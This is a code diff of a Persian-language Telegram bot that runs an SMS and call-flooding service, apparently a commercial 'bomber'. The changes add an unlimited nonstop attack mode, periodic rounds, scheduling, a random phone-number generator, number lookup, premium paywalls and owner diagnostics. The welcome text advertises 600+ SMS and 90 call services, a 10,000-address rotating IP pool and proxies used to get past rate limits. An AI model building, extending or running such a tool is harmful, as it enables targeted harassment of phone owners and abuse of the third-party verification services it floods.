@@ -4,7 +4,7 @@
 
 from __future__ import annotations
 
-import json, logging, os, secrets, threading, time
+import html, json, logging, os, secrets, threading, time
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
 import requests
@@ -14,9 +14,10 @@ from telebot import types
 from core import (
     ALL_APIS, BOT_TOKEN, BRAND, CALL_APIS, COOLDOWN, COUNT_PRESETS, DURATION_PRESETS,
     Engine, FORCE_CHANNELS, Health, LEVELS, LEVEL_ORDER, MAX_ATTACKS_PER_OWNER,
-    MAX_ATTACKS_PER_USER, MAX_COUNT, MAX_DURATION, METHODS, METHOD_ORDER, MIN_DURATION,
-    MODES, OWNER_IDS, SMS_APIS, VERSION, is_valid_phone, jalali_pretty, jalali_str,
-    jalali_to_timestamp, normalize_phone, start_job_loop, store,
+    MAX_ATTACKS_PER_USER, MAX_COUNT, MAX_DURATION, MAX_ROUNDS, METHODS, METHOD_ORDER,
+    MIN_DURATION, MODES, OPERATORS, OWNER_IDS, PROXIES, ROUND_PRESETS, SMS_APIS, VERSION,
+    is_valid_phone, jalali_pretty, jalali_str, jalali_to_timestamp, lookup_number,
+    normalize_phone, probe_sample, random_number, rss_mb, start_job_loop, store,
 )
 
 logging.basicConfig(level=logging.INFO, format="%(asctime)s │ %(levelname)-7s │ %(name)s │ %(message)s")
@@ -40,6 +41,10 @@ ARROW, CHECK, CROSS, DOT = "➜", "✓", "✕", "•"
 LIM, ACC, ETA, SPD = "≡", "≃", "≈", "∿"
 BACK_LABEL = "➜ بـازگـشـت"
 UNLOCK, LOCKED = "🔓", "🔒"
+
+
+def esc(v):
+    return html.escape(str(v or ""), quote=False)
 
 
 def btn(t, d, s=None):
@@ -114,15 +119,31 @@ def locked_mt(key):
     return store.get_set(f"lk_mt_{key}", "0") == "1"
 
 
+class Ans:
+    def __init__(self, cbid):
+        self.id = cbid
+        self.done = False
+
+    def say(self, text="", alert=False):
+        if self.done:
+            return
+        self.done = True
+        answer(self.id, text, alert)
+
+
 # ── متن‌ها ──
 def welcome(name, uid, mention):
     return (
         f"<b>پی.وای بمبر │ {BRAND}</b>\nورژن : <b>{VERSION}</b>\n\n"
         "— بزرگترین انجین ارسال انبوه [ OTC ] پیامک [ SMS ] و تماس [ CALL ] ایرانی و بین‌المللی\n\n"
         "— قابلیت‌ها\n\n"
-        "- پشتیبانی از سرویس های معروف روبیکا، اسنپ، دیوار، تپسی، دیجی‌کالا، واتساپ، تلگرام، اینستاگرام، اوبر، اسنپ‌چت و توییتر و..\n"
-        "- استخر آی‌پی چرخشی با تست سلامت پیش از حمله\n- پروکسی اختیاری و چرخشی\n- گزارش وضعیت زنده\n"
-        "- آمار کلی پیشرفته\n- پشتیبانی از سه حالت قدرتمند\n- سه روش حمله و زمان‌بندی\n- رابط کاربری ساده و آسان\n\n"
+        "- بیش از ۶۰۰ سرویس پیامکی و ۹۰ سرویس تماسی\n"
+        "- استخر ۱۰ هزارتایی آی‌پی با تست سلامت پیش از حمله\n"
+        "- چهار روش حمله : بی‌وقفه، زمان‌دار، تعدادی، دوره‌ای\n"
+        "- سه سطح قدرت و سه حالت ارسال\n"
+        "- زمان‌بندی با تاریخ شمسی\n"
+        "- شماره‌یاب، شماره‌ساز و بررسی غیرفعال بودن\n"
+        "- گزارش زنده، آمار کامل و پشتیبانی\n\n"
         f"{DOT} کاربر: {mention}\n{DOT} شناسه: <code>{uid}</code>\n"
         f"{DOT} وضعیت: {status_line(uid)}\n"
         f"{DOT} سرویس پیامکی: {len(SMS_APIS):,}\n{DOT} سرویس تماسی: {len(CALL_APIS):,}"
@@ -132,8 +153,8 @@ def welcome(name, uid, mention):
 def main_menu(owner):
     rows = [
         [btn("شروع حمله", "attack", "success")],
-        [btn("آمار من", "me", "primary"), btn("تنظیمات", "cfg", "primary")],
-        [btn("غیرفعال‌سازی شماره", "bl", "danger")],
+        [btn("آمار من", "me", "primary"), btn("ابزارها", "tools", "primary")],
+        [btn("تنظیمات", "cfg", "primary"), btn("غیرفعال‌سازی شماره", "bl", "danger")],
         [btn("پشتیبانی", "support", "primary"), btn("راهنما", "help", "primary")],
         [btn("اشتراک", "plan", "primary")],
     ]
@@ -142,8 +163,27 @@ def main_menu(owner):
     return kb(*rows)
 
 
+def tools_menu():
+    rows = [
+        [btn("شماره‌یاب", "tl:look", "success")],
+        [btn("شماره‌ساز تصادفی", "tl:rand", "primary")],
+        [btn("بررسی غیرفعال بودن", "tl:chk", "primary")],
+        [btn("فرمت‌های شماره", "tl:fmt", "primary")],
+        back(),
+    ]
+    return kb(*rows)
+
+
+def tools_text():
+    return ("<b>ابزارها</b>\n" + SEP +
+            "\n\n• شماره‌یاب — اپراتور، استان تقریبی و فرمت‌های معتبر\n"
+            "• شماره‌ساز — تولید شماره تصادفی بر اساس اپراتور\n"
+            "• بررسی غیرفعال بودن — جستجو در فهرست غیرفعال\n"
+            "• فرمت‌ها — تبدیل یک شماره به همه شکل‌های استاندارد")
+
+
 def force_join(m):
-    ch = "\n".join(f"{DOT} @{c}" for c in m)
+    ch = "\n".join(f"{DOT} @{esc(c)}" for c in m)
     return f"<b>عضویت اجباری</b>\n{SEP}\n\nابتدا در کانال‌های زیر عضو شوید:\n\n{ch}\n\nسپس «عضو شدم» را بزنید {ARROW}"
 
 
@@ -158,8 +198,7 @@ def level_menu(uid):
     rows = []
     for k in LEVEL_ORDER:
         c = LEVELS[k]
-        sp = (f"۱ در هر {int(1 / c['rate'])} ثانیه" if c["rate"] < 1
-              else f"{int(c['rate'] * 2)} در هر ۲ ثانیه") if c["rate"] else "بی‌نهایت"
+        sp = f"{int(c['rate'])} درخواست در ثانیه" if c["rate"] else "بدون محدودیت نرخ"
         if locked_lv(k):
             rows.append([btn(f"{c['label']} {LOCKED} — {sp}", f"lv:{k}", "danger")])
         else:
@@ -190,29 +229,18 @@ def ask_method(t, p):
     rows = []
     for k in METHOD_ORDER:
         lock = locked_mt(k)
-        prem = k == "s" and not p
         if lock:
             rows.append([btn(f"{METHODS[k]} {LOCKED}", f"mth:{k}", "danger")])
-        elif prem:
+        elif k in ("i", "r") and not p:
             rows.append([btn(f"{METHODS[k]} {LOCKED}", f"mth:{k}", "primary")])
         else:
             rows.append([btn(METHODS[k], f"mth:{k}", "primary")])
     rows.append(back("attack", "➜ بـازگـشـت به نوع"))
     return (f"<b>روش حمله</b>\n{SEP}\nهدف: <code>{t}</code>\n\nروش ارسال را انتخاب کنید:\n\n"
-            f"{DOT} تعداد — توقف پس از تحویل تعداد مشخص پیامک\n"
-            f"{DOT} زمان — توقف پس از پایان مدت\n"
-            f"{DOT} زمان‌بندی — اجرای خودکار؛ داخلش تعداد یا زمان را انتخاب می‌کنید"), kb(*rows)
-
-
-def ask_sched_kind(t):
-    rows = [
-        [btn("با تعداد", "sk:c", "primary")],
-        [btn("با زمان", "sk:d", "primary")],
-        back("mthb", "➜ بـازگـشـت به روش"),
-    ]
-    return (f"<b>زمان‌بندی حمله</b>\n{SEP}\nهدف: <code>{t}</code>\n\n"
-            "این حمله در تاریخ و ساعت انتخابی خودکار اجرا می‌شود.\n"
-            "حالا مشخص کنید مقدارش با تعداد باشد یا با زمان :"), kb(*rows)
+            f"{DOT} بی‌وقفه — تا توقف دستی ادامه دارد\n"
+            f"{DOT} زمان‌دار — پس از پایان مدت می‌ایستد\n"
+            f"{DOT} تعدادی — پس از تحویل تعداد مشخص می‌ایستد\n"
+            f"{DOT} دوره‌ای — هر دوره یک بار به همه سرویس‌ها"), kb(*rows)
 
 
 def ask_count(t, sch):
@@ -233,13 +261,23 @@ def ask_duration(t, sch):
             f"عددی بین {MIN_DURATION} تا {MAX_DURATION} ثانیه بفرستید یا بازه آماده را انتخاب کنید."), kb(*rows)
 
 
+def ask_rounds(t, sch):
+    ch = [btn(str(n), f"rd:{n}", "primary") for n in ROUND_PRESETS]
+    rows = [ch[i:i + 3] for i in range(0, len(ch), 3)]
+    rows.append(back("mthb", "➜ بـازگـشـت به روش"))
+    h = "<b>زمان‌بندی</b> — تعداد دوره" if sch else "<b>تعداد دوره</b>"
+    return (f"{h}\n{SEP}\nهدف: <code>{t}</code>\n\n"
+            f"در هر دوره به تمام سرویس‌ها یک درخواست زده می‌شود. سقف: {MAX_ROUNDS}"), kb(*rows)
+
+
 def confirm(t, lv, md, kind, val):
-    a = f"{val} پیامک" if kind == "c" else mmss(val)
+    a = {"c": f"{val} پیامک", "t": mmss(val), "r": f"{val} دوره", "i": "بی‌نهایت"}[kind]
     rows = [[btn(f"{CHECK} تایید و شروع", f"go:{kind}:{val}", "success")]]
     rows.append(back("mthb", "➜ بـازگـشـت به روش"))
     return (f"<b>بازبینی نهایی</b>\n{SEP}\n{DOT} هدف: <code>{t}</code>\n"
             f"{DOT} سطح: <b>{LEVELS[lv]['label']}</b>\n{DOT} نوع: <b>{MODES[md]}</b>\n"
-            f"{DOT} مقدار: <b>{a}</b>\n{SEP}\nدر صورت تایید، عملیات آغاز می‌شود {ARROW}"), kb(*rows)
+            f"{DOT} روش: <b>{METHODS[kind]}</b>\n{DOT} مقدار: <b>{a}</b>\n"
+            f"{SEP}\nدر صورت تایید، عملیات آغاز می‌شود {ARROW}"), kb(*rows)
 
 
 def date_menu():
@@ -268,12 +306,19 @@ def live_frame(e, s, i):
                 "لطفا صبر کنید، سپس حمله خودکار آغاز می‌شود.")
     names = list(e.last_names)
     n = names[i % len(names)] if names else "سرویس"
-    if s["amount"]:
-        clock, prog = f"{s['sent']} / {s['amount']}", bar(s["sent"], s["amount"])
+    m = s["method"]
+    if m == "c":
+        clock, prog = f"{s['sent']} / {s['amount']}", bar(s["sent"], s["amount"] or 1)
         eta = max(0, (s["amount"] - s["sent"]) / max(s["rps"], 0.3))
-    else:
+    elif m == "r":
+        clock = f"دوره {s['round_now']} / {s['rounds']}"
+        prog = bar(s["round_now"], s["rounds"] or 1)
+        eta = 0
+    elif m == "t":
         tot = s["duration"] or 1
         clock, prog, eta = f"{mmss(s['elapsed'])} / {mmss(tot)}", bar(s["elapsed"], tot), max(0, tot - s["elapsed"])
+    else:
+        clock, prog, eta = mmss(s["elapsed"]), bar(s["elapsed"], max(s["elapsed"], 1)), 0
     return (f"درحـال حـمـله{DOTS[i % 3]} [{n}]\n\n"
             f"{DOT} شماره مورد نظر : <code>{s['target']}</code>\n{DOT} زمان : {clock}\n{prog}\n\n"
             f"– گـزارش زنـده\n{CHECK} پیامک تحویل‌شده : {s['sent']:,}\n"
@@ -283,12 +328,14 @@ def live_frame(e, s, i):
 
 
 def report(d, reason):
-    a = f"{d['sent']} از {d['amount']} پیامک" if d.get("amount") else mmss(d.get("duration") or 0)
+    a = {"c": f"{d['sent']} از {d['amount']} پیامک", "t": mmss(d.get("duration") or 0),
+         "r": f"{d['round_now']} از {d['rounds']} دوره", "i": mmss(d.get("elapsed") or 0)}[d["method"]]
     return (f"<b>{reason}</b>\n{SEP}\n{DOT} هدف: <code>{d['target']}</code>\n"
             f"{DOT} سطح: <b>{LEVELS[d['level']]['label']}</b>\n{DOT} نوع: <b>{MODES[d['mode']]}</b>\n"
-            f"{DOT} مقدار: <b>{a}</b>\n{SEP}\n{CHECK} موفق: {d['sent']:,}\n"
-            f"{CROSS} ناموفق: {d['failed']:,}\n{LIM} محدودشده: {d['limited']:,}\n"
-            f"{ACC} دقت: {d['accuracy']:.0f}%\n{SPD} میانگین: {d['rps']:.1f} برثانیه")
+            f"{DOT} روش: <b>{METHODS[d['method']]}</b>\n{DOT} مقدار: <b>{a}</b>\n{SEP}\n"
+            f"{CHECK} موفق: {d['sent']:,}\n{CROSS} ناموفق: {d['failed']:,}\n"
+            f"{LIM} محدودشده: {d['limited']:,}\n{ACC} دقت: {d['accuracy']:.0f}%\n"
+            f"{SPD} میانگین: {d['rps']:.1f} برثانیه")
 
 
 def blocked(t):
@@ -302,19 +349,20 @@ def my_stats(uid):
     hist = store.user_attacks(uid)
     jobs = store.user_jobs(uid)
     lines = ["<b>آمـار مـن</b>", SEP,
-             f"{DOT} کاربر: {u.get('first_name') or '—'}",
+             f"{DOT} کاربر: {esc(u.get('first_name') or '—')}",
              f"{DOT} وضعیت: {status_line(uid)}",
              f"{DOT} حملات: {t['c']:,} │ {CHECK} {t['s']:,} │ {CROSS} {t['f']:,} │ {LIM} {t['l']:,}",
              f"{DOT} تماس: {t['cl']:,}", SEP, "<b>آخـریـن عـمـلـیـات</b>"]
-    lines += [f"{DOT} <code>{i['target']}</code> │ {i.get('level','—')} │ {CHECK} {i.get('sent',0):,} │ {CROSS} {i.get('failed',0):,}"
+    lines += [f"{DOT} <code>{esc(i['target'])}</code> │ {esc(i.get('method','—'))} │ "
+              f"{CHECK} {i.get('sent',0):,} │ {CROSS} {i.get('failed',0):,}"
               for i in hist] or ["هنوز عملیاتی ثبت نشده است."]
 
     rows = []
     if jobs:
         lines += [SEP, "<b>زمـان‌بنـدی‌هـا</b>"]
         for j in jobs:
-            lines.append(f"{DOT} <code>{j['target']}</code> │ "
-                         f"{time.strftime('%m-%d %H:%M', time.localtime(j['run_at']))} │ {j['status']}")
+            lines.append(f"{DOT} <code>{esc(j['target'])}</code> │ "
+                         f"{time.strftime('%m-%d %H:%M', time.localtime(j['run_at']))} │ {esc(j['status'])}")
             if j["status"] == "pending":
                 rows.append([btn(f"لغو {j['target']}", f"jc:{j['id']}", "danger")])
     rows.append(back())
@@ -329,7 +377,8 @@ def cfg_menu(uid):
     return ("<b>تنظیمات</b>\n" + SEP +
             "\n\nبا روشن بودن این گزینه، پیش از هر حمله نمونه‌ای از سرویس‌ها واقعا "
             "پروب می‌شوند، سالم‌ها جلوی صف قرار می‌گیرند و امتیازشان ذخیره می‌شود.\n\n"
-            f"وضعیت فعلی: {'روشن' if on else 'خاموش'}"), kb(*rows)
+            f"وضعیت فعلی: {'روشن' if on else 'خاموش'}\n"
+            f"پروکسی زنده: {PROXIES.alive()} از {len(PROXIES)}"), kb(*rows)
 
 
 def plan_text(uid):
@@ -346,16 +395,14 @@ def plan_text(uid):
 
 
 def help_text():
-    return (f"<b>راهنما</b>\n{SEP}\n<b>سطوح</b>\n{DOT} ضعیف — یک درخواست در هر ۵ ثانیه\n"
-            f"{DOT} معمولی — ده درخواست در هر ۲ ثانیه\n{DOT} ویژه — بدون محدودیت نرخ\n\n"
+    return (f"<b>راهنما</b>\n{SEP}\n<b>سطوح</b>\n{DOT} ضعیف — ۳۰ درخواست در ثانیه\n"
+            f"{DOT} معمولی — ۱۵۰ درخواست در ثانیه\n{DOT} ویژه — بدون محدودیت نرخ\n\n"
             f"<b>نوع</b>\n{DOT} {MODES['SMS']}\n{DOT} {MODES['CALL']}\n{DOT} {MODES['NUCLEAR']}\n\n"
-            f"<b>روش</b>\n{DOT} تعداد — توقف پس از تحویل تعداد مشخص پیامک\n"
-            f"{DOT} زمان — توقف پس از پایان مدت\n"
-            f"{DOT} زمان‌بندی — اجرای خودکار؛ داخلش تعداد یا زمان را انتخاب می‌کنید (ویژه)\n\n"
+            f"<b>روش</b>\n{DOT} بی‌وقفه — تا توقف دستی\n{DOT} زمان‌دار — تا پایان مدت\n"
+            f"{DOT} تعدادی — تا تحویل تعداد مشخص\n{DOT} دوره‌ای — دوره به دوره روی همه سرویس‌ها\n\n"
             f"<b>نتیجه‌ها</b>\n{DOT} موفق — پذیرفته‌شده\n{DOT} محدودشده — نرخ بسته شده\n"
             f"{DOT} ناموفق — رد یا خطای شبکه\n\n"
-            f"<b>دقت</b>\nهر پاسخ با کد وضعیت و بدنه ارزیابی می‌شود و درصد دقت روی "
-            "پاسخ‌های قابل‌تفکیک محاسبه می‌شود.\n\n"
+            f"<b>ابزارها</b>\nشماره‌یاب، شماره‌ساز، بررسی غیرفعال بودن و فرمت‌های شماره در منوی ابزارها.\n\n"
             f"<b>دستورها</b>\n{DOT} /start\n{DOT} /cancel\n{DOT} /stats\n{DOT} /id")
 
 
@@ -411,25 +458,25 @@ def access_text():
 
 def bl_panel(items):
     lines = ["<b>فهرست غیرفعال</b>", SEP]
-    lines += [f"{DOT} <code>{i['phone']}</code> │ <code>{i['added_by']}</code>" for i in items] or ["خالی است."]
+    lines += [f"{DOT} <code>{esc(i['phone'])}</code> │ <code>{i['added_by']}</code>" for i in items] or ["خالی است."]
     return "\n".join(lines)
 
 
 def health_panel(best, worst):
     lines = ["<b>سلامت سرویس‌ها</b>", SEP, "<b>سالم‌ترین</b>"]
-    lines += [f"{DOT} {r['score']:+d} │ {r['key']}" for r in best] or ["داده‌ای نیست."]
+    lines += [f"{DOT} {r['score']:+d} │ {esc(r['key'])}" for r in best] or ["داده‌ای نیست."]
     lines += [SEP, "<b>ضعیف‌ترین</b>"]
-    lines += [f"{DOT} {r['score']:+d} │ {r['key']}" for r in worst] or ["داده‌ای نیست."]
+    lines += [f"{DOT} {r['score']:+d} │ {esc(r['key'])}" for r in worst] or ["داده‌ای نیست."]
     return "\n".join(lines)
 
 
 def settings_text():
     v = {"سرویس کل": f"{len(ALL_APIS):,}", "سرویس پیامکی": f"{len(SMS_APIS):,}",
          "سرویس تماسی": f"{len(CALL_APIS):,}", "سقف مدت": f"{MAX_DURATION} ثانیه",
-         "سقف تعداد": MAX_COUNT, "فاصله حملات": f"{COOLDOWN} ثانیه",
+         "سقف تعداد": MAX_COUNT, "سقف دوره": MAX_ROUNDS, "فاصله حملات": f"{COOLDOWN} ثانیه",
          "سهمیه رایگان": "۱ روزانه", "مالکان": "، ".join(map(str, OWNER_IDS)),
          "کانال‌ها": "، ".join(FORCE_CHANNELS) or "—"}
-    return "<b>تنظیمات</b>\n" + SEP + "\n" + "\n".join(f"{DOT} {k}: {v_}" for k, v_ in v.items())
+    return "<b>تنظیمات</b>\n" + SEP + "\n" + "\n".join(f"{DOT} {k}: {esc(v_)}" for k, v_ in v.items())
 
 
 # ── لایه تلگرام ──
@@ -547,7 +594,8 @@ def purge():
 
 
 def running(uid):
-    return sum(1 for e in ACTIVE.values() if e.uid == uid and not e.stopped)
+    with LOCK:
+        return sum(1 for e in ACTIVE.values() if e.uid == uid and not e.stopped)
 
 
 def max_run(uid):
@@ -559,7 +607,7 @@ def max_run(uid):
 def home(cid, mid, uid):
     pop(uid)
     u = store.user(uid) or {}
-    n = u.get("first_name") or "کاربر"
+    n = esc(u.get("first_name") or "کاربر")
     edit(cid, mid, welcome(n, uid, f'<a href="tg://user?id={uid}">{n}</a>'), main_menu(is_owner(uid)))
 
 
@@ -570,7 +618,7 @@ def cmd_start(m: types.Message):
     store.touch(uid, m.from_user.username or "", m.from_user.first_name or "")
     if not gate(m.chat.id, uid):
         return
-    n = m.from_user.first_name or "کاربر"
+    n = esc(m.from_user.first_name or "کاربر")
     send(m.chat.id, welcome(n, uid, f'<a href="tg://user?id={uid}">{n}</a>'), main_menu(is_owner(uid)))
 
 
@@ -594,7 +642,8 @@ def cmd_stats(m: types.Message):
 @bot.message_handler(commands=["cancel"])
 def cmd_cancel(m: types.Message):
     uid = m.from_user.id
-    act = [e for e in ACTIVE.values() if e.uid == uid and not e.stopped]
+    with LOCK:
+        act = [e for e in ACTIVE.values() if e.uid == uid and not e.stopped]
     if not act:
         send(m.chat.id, "عملیات فعالی ندارید.")
         return
@@ -603,39 +652,62 @@ def cmd_cancel(m: types.Message):
     send(m.chat.id, f"{len(act)} عملیات در حال توقف است.")
 
 
+@bot.message_handler(commands=["diag"])
+def cmd_diag(m: types.Message):
+    if not is_owner(m.from_user.id):
+        return
+    cid = m.chat.id
+    send(cid, f"<b>در حال تست ۱۲ سرویس</b>\n{DOT} رم: {rss_mb()} مگابایت")
+
+    def runner():
+        rows = probe_sample(12)
+        lines = [f"<b>نتیجه تست</b>\n{SEP}",
+                 f"{DOT} سرویس کل: {len(ALL_APIS):,}",
+                 f"{DOT} سرویس تماسی: {len(CALL_APIS):,}",
+                 f"{DOT} پروکسی زنده: {PROXIES.alive()}",
+                 f"{DOT} رم: {rss_mb()} مگابایت", SEP]
+        for n, code, res in rows:
+            lines.append(f"{DOT} {esc(n)} │ <code>{code}</code> │ {res}")
+        send(cid, "\n".join(lines))
+
+    threading.Thread(target=runner, daemon=True).start()
+
+
 # ── روتر ──
 @bot.callback_query_handler(func=lambda _: True)
 def on_cb(cb: types.CallbackQuery):
     uid = cb.from_user.id
     cid, mid, data = cb.message.chat.id, cb.message.message_id, cb.data or ""
+    a = Ans(cb.id)
     store.touch(uid, cb.from_user.username or "", cb.from_user.first_name or "")
 
     m = missing(uid)
     if m:
-        answer(cb.id, "ابتدا در کانال‌ها عضو شوید.", alert=True)
+        a.say("ابتدا در کانال‌ها عضو شوید.", True)
         edit(cid, mid, force_join(m), force_join_kb(m))
         return
     u = store.user(uid)
     if u and u["is_blocked"] and not is_owner(uid):
-        answer(cb.id, "دسترسی شما مسدود است.", alert=True)
+        a.say("دسترسی شما مسدود است.", True)
         return
 
-    answer(cb.id)
     try:
-        route(cid, mid, uid, data, cb.id)
+        route(cid, mid, uid, data, a)
     except Exception:
         log.exception("cb %s", data)
         edit(cid, mid, "خطایی رخ داد. دوباره تلاش کنید.", kb(back()))
+    finally:
+        a.say()
 
 
-def route(cid, mid, uid, data, cbid=None):
+def route(cid, mid, uid, data, a):
     st = peek(uid) or {}
 
     if data == "home":
         home(cid, mid, uid)
     elif data == "admin":
         if not is_owner(uid):
-            edit(cid, mid, "دسترسی ندارید.", kb(back()))
+            a.say("دسترسی ندارید.", True)
             return
         edit(cid, mid, "<b>پنل مالک</b>", admin_menu())
     elif data == "check_join":
@@ -651,58 +723,55 @@ def route(cid, mid, uid, data, cbid=None):
     elif data.startswith("lv:"):
         lv = data.split(":", 1)[1]
         if locked_lv(lv):
-            answer(cbid, "این سطح توسط مالک بسته شده است.", alert=True)
+            a.say("این سطح توسط مالک بسته شده است.", True)
             return
         if not premium(uid) and lv != "weak":
-            answer(cbid, "این سطح مخصوص نسخه ویژه است.", alert=True)
+            a.say("این سطح مخصوص نسخه ویژه است.", True)
+            return
         merge(uid, step="mode", level=lv)
         edit(cid, mid, "لطفا نوع بمبر را انتخاب کنید :", mode_menu(uid))
     elif data.startswith("md:"):
         md = data.split(":", 1)[1]
         if locked_md(md):
-            answer(cbid, "این نوع توسط مالک بسته شده است.", alert=True)
+            a.say("این نوع توسط مالک بسته شده است.", True)
             return
         lv = st.get("level", "weak")
         if not premium(uid) and md != "SMS":
-            answer(cbid, "این نوع مخصوص نسخه ویژه است.", alert=True)
+            a.say("این نوع مخصوص نسخه ویژه است.", True)
+            return
         merge(uid, step="target", level=lv, mode=md)
         edit(cid, mid, ask_target(lv, md), kb(back("attack", "➜ بـازگـشـت به نوع")))
     elif data == "mthb":
         merge(uid, step="method", sched=False, kind=None)
         edit(cid, mid, *ask_method(st["target"], premium(uid)))
-    elif data == "mth:c":
-        if locked_mt("c"):
-            answer(cbid, "این روش توسط مالک بسته شده است.", alert=True)
+    elif data.startswith("mth:"):
+        k = data.split(":", 1)[1]
+        if locked_mt(k):
+            a.say("این روش توسط مالک بسته شده است.", True)
             return
-        merge(uid, step="count", kind="c", sched=False)
-        edit(cid, mid, *ask_count(st["target"], False))
-    elif data == "mth:d":
-        if locked_mt("d"):
-            answer(cbid, "این روش توسط مالک بسته شده است.", alert=True)
+        if k in ("i", "r") and not premium(uid):
+            a.say("این روش مخصوص نسخه ویژه است.", True)
             return
-        merge(uid, step="duration", kind="d", sched=False)
-        edit(cid, mid, *ask_duration(st["target"], False))
-    elif data == "mth:s":
-        if locked_mt("s"):
-            answer(cbid, "این روش توسط مالک بسته شده است.", alert=True)
-            return
-        if not premium(uid):
-            answer(cbid, "زمان‌بندی مخصوص نسخه ویژه است.", alert=True)
-            edit(cid, mid, "زمان‌بندی مخصوص نسخه ویژه است.", kb(back("attack")))
-            return
-        merge(uid, step="sched_kind", sched=True, kind=None)
-        edit(cid, mid, *ask_sched_kind(st["target"]))
-    elif data == "sk:c":
-        merge(uid, step="count", kind="c", sched=True)
-        edit(cid, mid, *ask_count(st["target"], True))
-    elif data == "sk:d":
-        merge(uid, step="duration", kind="d", sched=True)
-        edit(cid, mid, *ask_duration(st["target"], True))
+        if k == "i":
+            merge(uid, step="confirm", kind="i", value=0)
+            edit(cid, mid, *confirm(st["target"], st["level"], st["mode"], "i", 0))
+        elif k == "t":
+            merge(uid, step="duration", kind="t", sched=False)
+            edit(cid, mid, *ask_duration(st["target"], False))
+        elif k == "c":
+            merge(uid, step="count", kind="c", sched=False)
+            edit(cid, mid, *ask_count(st["target"], False))
+        else:
+            merge(uid, step="rounds", kind="r", sched=False)
+            edit(cid, mid, *ask_rounds(st["target"], False))
     elif data.startswith("cn:"):
         merge(uid, kind="c", value=int(data.split(":", 1)[1]))
         finish_value(cid, mid, uid)
     elif data.startswith("dr:"):
-        merge(uid, kind="d", value=int(data.split(":", 1)[1]))
+        merge(uid, kind="t", value=int(data.split(":", 1)[1]))
+        finish_value(cid, mid, uid)
+    elif data.startswith("rd:"):
+        merge(uid, kind="r", value=int(data.split(":", 1)[1]))
         finish_value(cid, mid, uid)
     elif data == "schd":
         edit(cid, mid, "<b>تاریخ اجرا را انتخاب کنید</b>", date_menu())
@@ -722,7 +791,8 @@ def route(cid, mid, uid, data, cbid=None):
         _, kind, val = data.split(":")
         launch(cid, mid, uid, st.get("target"), st.get("level"), st.get("mode"), kind, int(val))
     elif data.startswith("stop:"):
-        e = ACTIVE.get(data.split(":", 1)[1])
+        with LOCK:
+            e = ACTIVE.get(data.split(":", 1)[1])
         if e and not e.stopped:
             e.stop("درخواست کاربر")
             edit(cid, mid, "در حال توقف...", kb())
@@ -744,6 +814,27 @@ def route(cid, mid, uid, data, cbid=None):
         edit(cid, mid, plan_text(uid), kb(back()))
     elif data == "help":
         edit(cid, mid, help_text(), kb(back()))
+    elif data == "tools":
+        edit(cid, mid, tools_text(), tools_menu())
+    elif data == "tl:look":
+        set_state(uid, step="tool_look")
+        edit(cid, mid, "شماره را برای شناسایی بفرستید:", kb(back("tools", "➜ بـازگـشـت به ابزارها")))
+    elif data == "tl:fmt":
+        set_state(uid, step="tool_fmt")
+        edit(cid, mid, "شماره را برای تبدیل فرمت بفرستید:", kb(back("tools", "➜ بـازگـشـت به ابزارها")))
+    elif data == "tl:chk":
+        set_state(uid, step="tool_chk")
+        edit(cid, mid, "شماره را برای بررسی غیرفعال بودن بفرستید:", kb(back("tools", "➜ بـازگـشـت به ابزارها")))
+    elif data == "tl:rand":
+        rows = [[btn(op, f"rnd:{op}", "primary")] for op in OPERATORS]
+        rows.append(back("tools", "➜ بـازگـشـت به ابزارها"))
+        edit(cid, mid, "اپراتور را انتخاب کنید:", kb(*rows))
+    elif data.startswith("rnd:"):
+        op = data.split(":", 1)[1]
+        nums = "\n".join(f"{DOT} <code>{random_number(op)}</code>" for _ in range(8))
+        edit(cid, mid, f"<b>{esc(op)}</b>\n{SEP}\n{nums}",
+             kb([btn("۸ شماره دیگر", f"rnd:{op}", "primary")],
+                back("tools", "➜ بـازگـشـت به ابزارها")))
     elif data == "support":
         if store.get_set("support_on", "1") != "1":
             edit(cid, mid, "پشتیبانی موقتا بسته است.", kb(back()))
@@ -764,6 +855,8 @@ def route(cid, mid, uid, data, cbid=None):
     elif data.startswith("a:"):
         if is_owner(uid):
             admin_route(cid, mid, uid, data)
+        else:
+            a.say("دسترسی ندارید.", True)
 
 
 def finish_value(cid, mid, uid):
@@ -791,14 +884,15 @@ def create_job(cid, mid, uid, st, minute):
     if stamp <= int(time.time()) + 30:
         edit(cid, mid, "این زمان گذشته است.", kb(back("attack")))
         return
-    store.add_job(uid, st["target"], st["mode"], st["level"],
-                  st["value"] if st["kind"] == "d" else None,
-                  st["value"] if st["kind"] == "c" else None, stamp)
+    kind, val = st["kind"], st["value"]
+    store.add_job(uid, st["target"], st["mode"], st["level"], kind,
+                  val if kind == "t" else None,
+                  val if kind == "c" else None,
+                  val if kind == "r" else None, stamp)
     pop(uid)
     edit(cid, mid, f"{CHECK} <b>زمان‌بندی ثبت شد</b>\n\n{DOT} هدف: <code>{st['target']}</code>\n"
          f"{DOT} اجرا: {time.strftime('%Y-%m-%d %H:%M', time.localtime(stamp))}\n"
-         f"{DOT} روش: {METHODS[st['kind']]} {DOT} مقدار: {st['value']}\n"
-         f"{DOT} سطح: {LEVELS[st['level']]['label']}", kb(back()))
+         f"{DOT} روش: {METHODS[kind]}\n{DOT} سطح: {LEVELS[st['level']]['label']}", kb(back()))
 
 
 def admin_route(cid, mid, uid, data):
@@ -807,17 +901,10 @@ def admin_route(cid, mid, uid, data):
 
     if data == "a:acc":
         edit(cid, mid, access_text(), access_menu())
-    elif data.startswith("a:lk_lv:"):
-        k = data.rsplit(":", 1)[1]
-        store.set_set(f"lk_lv_{k}", "0" if locked_lv(k) else "1")
-        edit(cid, mid, access_text(), access_menu())
-    elif data.startswith("a:lk_md:"):
-        k = data.rsplit(":", 1)[1]
-        store.set_set(f"lk_md_{k}", "0" if locked_md(k) else "1")
-        edit(cid, mid, access_text(), access_menu())
-    elif data.startswith("a:lk_mt:"):
-        k = data.rsplit(":", 1)[1]
-        store.set_set(f"lk_mt_{k}", "0" if locked_mt(k) else "1")
+    elif data.startswith("a:lk_"):
+        _, _, kind, k = data.split(":")
+        fn = {"lv": locked_lv, "md": locked_md, "mt": locked_mt}[kind]
+        store.set_set(f"lk_{kind}_{k}", "0" if fn(k) else "1")
         edit(cid, mid, access_text(), access_menu())
     elif data == "a:bcc":
         set_state(uid, step="bc", mode="copy")
@@ -861,7 +948,7 @@ def admin_route(cid, mid, uid, data):
         t = store.totals()
         edit(cid, mid, f"<b>پایش</b> {time.strftime('%H:%M:%S')}\n{SEP}\n"
              f"کاربران: {t['users']:,}\nحملات: {t['attacks']:,}\nموفق: {t['sent']:,}\n"
